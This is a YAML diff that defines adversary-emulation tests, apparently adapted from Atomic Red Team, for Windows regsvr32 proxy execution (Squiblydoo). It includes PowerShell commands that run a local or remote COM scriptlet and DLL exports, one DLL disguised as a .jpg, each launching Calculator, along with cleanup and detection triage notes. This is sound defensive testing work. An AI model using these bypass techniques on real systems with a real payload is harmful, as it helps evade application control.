@@ -1,0 +1,285 @@
+attack_technique: T1218.010
+display_name: 'System Binary Proxy Execution: Regsvr32'
+tactics:
+  - stealth
+description: |
+  Adversaries use regsvr32.exe, a signed Windows binary, to run code: COM scriptlets loaded from files or URLs through scrobj.dll (Squiblydoo), and DLL exports such as DllRegisterServer and DllInstall. Application control that trusts Microsoft-signed binaries lets this through.
+defenses:
+  - Blocking regsvr32 network connections and scrobj.dll scriptlets (ASR rules, application control).
+tests:
+  - id: c866158d-7d83-488d-ad09-ec25dfc0866d
+    name: Local COM scriptlet run with regsvr32 /i scrobj.dll (Squiblydoo)
+    description: Runs ART's RegSvr32.sct through regsvr32 /s /u /i:<file> scrobj.dll; the scriptlet's JScript starts
+      Calculator.
+    source:
+      type: art
+      art_guid: 449aa403-6aba-47ce-8a37-247d21ef0306
+      art_name: Regsvr32 local COM scriptlet execution
+      changes: RegSvr32.sct comes from the hash-pinned manifest; success checks Calculator started; cleanup stops
+        only the Calculator the test started.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: art-t1218-010-sct
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1218.010-before.txt"
+        & "$env:windir\System32\regsvr32.exe" /s /u /i:"#{tool:art-t1218-010-sct}" scrobj.dll
+        $n = 0
+        for ($i = 0; $i -lt 10; $i++) { $n = @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1218.010-before.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count; if ($n -gt 0) { break }; Start-Sleep -Seconds 1 }
+        if ($n -eq 0) { exit 1 }
+        exit 0
+    success_criteria: Calculator starts through regsvr32.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.010-before.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1218.010-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.010-before.txt")
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1218.010-before.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: regsvr32.exe with /i:<file or URL> and scrobj.dll (Squiblydoo), regsvr32 loading DLLs from user folders
+        or with non-DLL extensions, regsvr32 making network connections, and children of regsvr32.exe (here calc.exe).
+      false_positives: Installers register DLLs from Program Files and System32; scriptlets, URLs, user folders and
+        odd extensions are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1218/010/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.010/T1218.010.yaml
+
+  - id: 2c15e7e6-f72d-4bd1-a673-65b0c3c3dd1d
+    name: Remote COM scriptlet run with regsvr32 /i:<URL> scrobj.dll (Squiblydoo)
+    description: Runs a scriptlet straight from a URL with regsvr32 /s /u /i:<URL> scrobj.dll, the original Squiblydoo
+      technique.
+    source:
+      type: art
+      art_guid: c9d0c4ef-8a96-4794-a75b-3d3a5e6f2a36
+      art_name: Regsvr32 remote COM scriptlet execution
+      changes: The URL points at ART's RegSvr32.sct at a fixed commit instead of master; success checks Calculator
+        started; cleanup stops only the Calculator the test started.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      url:
+        description: Scriptlet URL.
+        type: string
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1218.010/src/RegSvr32.sct
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1218.010-before.txt"
+        & "$env:windir\System32\regsvr32.exe" /s /u /i:#{url} scrobj.dll
+        $n = 0
+        for ($i = 0; $i -lt 10; $i++) { $n = @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1218.010-before.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count; if ($n -gt 0) { break }; Start-Sleep -Seconds 1 }
+        if ($n -eq 0) { exit 1 }
+        exit 0
+    success_criteria: Calculator starts through regsvr32.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.010-before.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1218.010-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.010-before.txt")
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1218.010-before.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: regsvr32.exe with /i:<file or URL> and scrobj.dll (Squiblydoo), regsvr32 loading DLLs from user folders
+        or with non-DLL extensions, regsvr32 making network connections, and children of regsvr32.exe (here calc.exe).
+      false_positives: Installers register DLLs from Program Files and System32; scriptlets, URLs, user folders and
+        odd extensions are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1218/010/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.010/T1218.010.yaml
+
+  - id: ecb7df5c-1ad4-49a3-bfe8-374291d9e1a6
+    name: DLL registered with the 32-bit regsvr32 (DllRegisterServer)
+    description: Registers ART's AllTheThings DLL with regsvr32 /s, which calls its DllRegisterServer export; the
+      export starts Calculator.
+    source:
+      type: art
+      art_guid: 08ffca73-9a3d-471a-aeb0-68b4aa3ab37b
+      art_name: Regsvr32 local DLL execution
+      changes: AllTheThingsx86.dll comes from the hash-pinned manifest; the 32-bit regsvr32 in SysWOW64 is used on
+        64-bit Windows, as in ART; success checks Calculator started; cleanup stops only the Calculator the test started.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: art-t1218-010-allthethings-x86
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1218.010-before.txt"
+        $r = if ($env:PROCESSOR_ARCHITECTURE -eq "AMD64") { "$env:windir\SysWOW64\regsvr32.exe" } else { "$env:windir\System32\regsvr32.exe" }
+        & $r /s "#{tool:art-t1218-010-allthethings-x86}"
+        $n = 0
+        for ($i = 0; $i -lt 10; $i++) { $n = @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1218.010-before.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count; if ($n -gt 0) { break }; Start-Sleep -Seconds 1 }
+        if ($n -eq 0) { exit 1 }
+        exit 0
+    success_criteria: Calculator starts through regsvr32.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.010-before.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1218.010-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.010-before.txt")
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1218.010-before.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: regsvr32.exe with /i:<file or URL> and scrobj.dll (Squiblydoo), regsvr32 loading DLLs from user folders
+        or with non-DLL extensions, regsvr32 making network connections, and children of regsvr32.exe (here calc.exe).
+      false_positives: Installers register DLLs from Program Files and System32; scriptlets, URLs, user folders and
+        odd extensions are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1218/010/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.010/T1218.010.yaml
+
+  - id: 14a686ce-8b2f-4a69-9191-3880ac07ea0a
+    name: DLL with a .jpg extension registered with regsvr32
+    description: Copies a DLL to TEMP with a .jpg extension and registers it with regsvr32 /s, showing regsvr32 accepts
+      any extension.
+    source:
+      type: art
+      art_guid: 1ae5ea1f-0a4e-4e54-b2f5-4ac328a7f421
+      art_name: Regsvr32 Registering Non DLL
+      changes: ART registers a copy of shell32.dll and unregisters it in cleanup, which can repoint or remove Windows
+        shell COM registrations; this test renames ART's AllTheThings DLL instead, whose registration only starts
+        Calculator and changes nothing; the .jpg copy is removed in cleanup; success checks Calculator started; cleanup
+        stops only the Calculator the test started.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: art-t1218-010-allthethings-x86
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1218.010-before.txt"
+        Copy-Item "#{tool:art-t1218-010-allthethings-x86}" "$env:TEMP\simtest-T1218.010.jpg"
+        $r = if ($env:PROCESSOR_ARCHITECTURE -eq "AMD64") { "$env:windir\SysWOW64\regsvr32.exe" } else { "$env:windir\System32\regsvr32.exe" }
+        & $r /s "$env:TEMP\simtest-T1218.010.jpg"
+        $n = 0
+        for ($i = 0; $i -lt 10; $i++) { $n = @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1218.010-before.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count; if ($n -gt 0) { break }; Start-Sleep -Seconds 1 }
+        if ($n -eq 0) { exit 1 }
+        exit 0
+    success_criteria: regsvr32 registers the renamed DLL and Calculator starts.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.010-before.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+        Remove-Item "$env:TEMP\simtest-T1218.010.jpg" -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (Test-Path "$env:TEMP\simtest-T1218.010.jpg") { exit 1 }
+        if (-not (Test-Path "$env:TEMP\simtest-T1218.010-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.010-before.txt")
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1218.010-before.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: regsvr32.exe with /i:<file or URL> and scrobj.dll (Squiblydoo), regsvr32 loading DLLs from user folders
+        or with non-DLL extensions, regsvr32 making network connections, and children of regsvr32.exe (here calc.exe).
+      false_positives: Installers register DLLs from Program Files and System32; scriptlets, URLs, user folders and
+        odd extensions are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1218/010/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.010/T1218.010.yaml
+
+  - id: d18da45f-c932-4124-a3d7-8056dbe13e0b
+    name: DLL installed with regsvr32 /i (DllInstall)
+    description: Runs regsvr32 /s /i on ART's AllTheThings DLL, which calls its DllInstall export; the export starts
+      Calculator.
+    source:
+      type: art
+      art_guid: 9d71c492-ea2e-4c08-af16-c6994cdf029f
+      art_name: Regsvr32 Silent DLL Install Call DllRegisterServer
+      changes: AllTheThingsx86.dll comes from the hash-pinned manifest; the 32-bit regsvr32 in SysWOW64 is called
+        directly on 64-bit Windows, because the DLL is 32-bit (ART calls the 64-bit one, which hands 32-bit DLLs over
+        to the SysWOW64 copy); success checks Calculator started; cleanup stops only the Calculator the test started.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: art-t1218-010-allthethings-x86
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1218.010-before.txt"
+        $r = if ($env:PROCESSOR_ARCHITECTURE -eq "AMD64") { "$env:windir\SysWOW64\regsvr32.exe" } else { "$env:windir\System32\regsvr32.exe" }
+        & $r /s /i "#{tool:art-t1218-010-allthethings-x86}"
+        $n = 0
+        for ($i = 0; $i -lt 10; $i++) { $n = @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1218.010-before.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count; if ($n -gt 0) { break }; Start-Sleep -Seconds 1 }
+        if ($n -eq 0) { exit 1 }
+        exit 0
+    success_criteria: Calculator starts through regsvr32.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.010-before.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1218.010-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.010-before.txt")
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1218.010-before.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: regsvr32.exe with /i:<file or URL> and scrobj.dll (Squiblydoo), regsvr32 loading DLLs from user folders
+        or with non-DLL extensions, regsvr32 making network connections, and children of regsvr32.exe (here calc.exe).
+      false_positives: Installers register DLLs from Program Files and System32; scriptlets, URLs, user folders and
+        odd extensions are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1218/010/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.010/T1218.010.yaml
